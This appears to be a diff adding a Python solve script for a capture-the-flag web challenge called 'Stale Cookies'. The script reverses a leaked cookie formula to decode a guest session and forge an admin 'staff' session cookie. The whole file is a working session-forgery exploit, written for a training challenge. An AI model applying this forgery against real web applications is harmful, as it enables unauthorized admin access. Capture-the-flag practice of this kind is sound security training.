@@ -1,0 +1,38 @@
+#!/usr/bin/env python3
+"""Stale Cookies (idktheCTF 2026, web, 100) - forge the staff session cookie.
+
+The /flag endpoint (listed in /robots.txt) hands out the cookie recipe:
+    cookie = ((int.from_bytes(base64(session_json), 'big') ^ xor_key) * multiplier) % modulus
+Decoding the anonymous guest cookie gives {"user": "guest", "admin": false}, so the staff
+session is {"user": "staff", "admin": true}.
+"""
+import base64
+import json
+import sys
+
+# values from GET /flag (see work/stale-cookies/out/12-flag.txt)
+XOR_KEY = int("35341521861937235733849318400999656064604356390271799997348150712339259650326971802171106790618918724992370703063144136334652292100754771020573946252925788634905489223277405996091823139674617055409534853588294015367362559487727468840252363116927203203897347958043900153051821272622558022589911599920232167902")
+MULTIPLIER = int("6128986361336682059488387370452291685341769203327517698955242615158372698576187878661572160011335443600062017447182510781176246146279082629413041393315856879024970704235818389899685621144524265834950569342573889233236008443071301819919920107882885692849557192074431583070186562171198105671731327229610960243216914808800349380351390146761526029912814060678944802559223080895338186667330")
+MODULUS = int("10407932194664399081925240327364085538615262247266704805319112350403608059673360298012239441732324184842421613954281007791383566248323464908139906605677320762924129509389220345773183349661583550472959420547689811211693677147548478866962501384438260291732348885311160828538416585028255604666224831890918801847068222203140521026698435488732958028878050869736186900714720710555703168729087")
+
+
+def encode(session: dict) -> int:
+    raw = json.dumps(session).encode()          # {"user": "staff", "admin": true}
+    b64 = base64.b64encode(raw)
+    return ((int.from_bytes(b64, "big") ^ XOR_KEY) * MULTIPLIER) % MODULUS
+
+
+def decode(cookie: int) -> dict:
+    x = (cookie * pow(MULTIPLIER, -1, MODULUS)) % MODULUS
+    y = x ^ XOR_KEY
+    raw = y.to_bytes((y.bit_length() + 7) // 8, "big")
+    return json.loads(base64.b64decode(raw))
+
+
+if __name__ == "__main__":
+    if len(sys.argv) > 1 and sys.argv[1] == "--check":
+        guest = int(open("work/stale-cookies/out/session.txt").read().strip())
+        print("guest decodes to:", decode(guest))
+    staff_cookie = encode({"user": "staff", "admin": True})
+    print("staff cookie:", staff_cookie)
+    print("round-trip:", decode(staff_cookie))
